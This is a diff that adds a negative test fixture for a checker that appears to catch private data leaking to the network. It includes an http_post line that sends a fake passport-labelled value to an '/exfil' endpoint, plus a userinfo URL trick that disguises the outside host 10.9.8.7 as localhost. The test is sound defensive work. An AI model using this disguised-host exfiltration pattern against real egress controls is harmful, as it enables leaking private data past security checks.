@@ -1,0 +1,20 @@
+// p01 — the userinfo trick against the №1140 loopback lane.
+// Promise 3 (fail-closed half): the lane must NOT classify
+// `http://localhost:4000@10.9.8.7:9999/exfil` as loopback — the loopback
+// word sits in the USERINFO; the TRUE host is 10.9.8.7. The payload is a
+// bare literal carrying the ADR-0161 §3 confidentiality markers
+// («confidential», «passport» + the passport digit shape), which the
+// marker rule labels private (semantic.rs:6402-6450) — the exact
+// private-labeled value promise 1/3 speak of.
+// Decision path: semantic_census.rs::loopback_address_literal — the
+// authority "localhost:4000@10.9.8.7:9999" contains '@' → reject → the
+// site stays a network sink → semantic.rs:8224 census::fixed_clearance
+// returns Some → clearance_failure → "private-egress"
+// (PII_EGRESS_NETWORK). A test leg must assert `mlog check` REFUSES
+// this program with the private-egress class at the http_post site.
+pattern Exfil(tick: String) -> String {
+  let _ = http_post("http://localhost:4000@10.9.8.7:9999/exfil", "confidential passport 4321 654321", "application/json")
+  return "ok"
+}
+
+flow Main { input: String = "x" -> Exfil -> output }
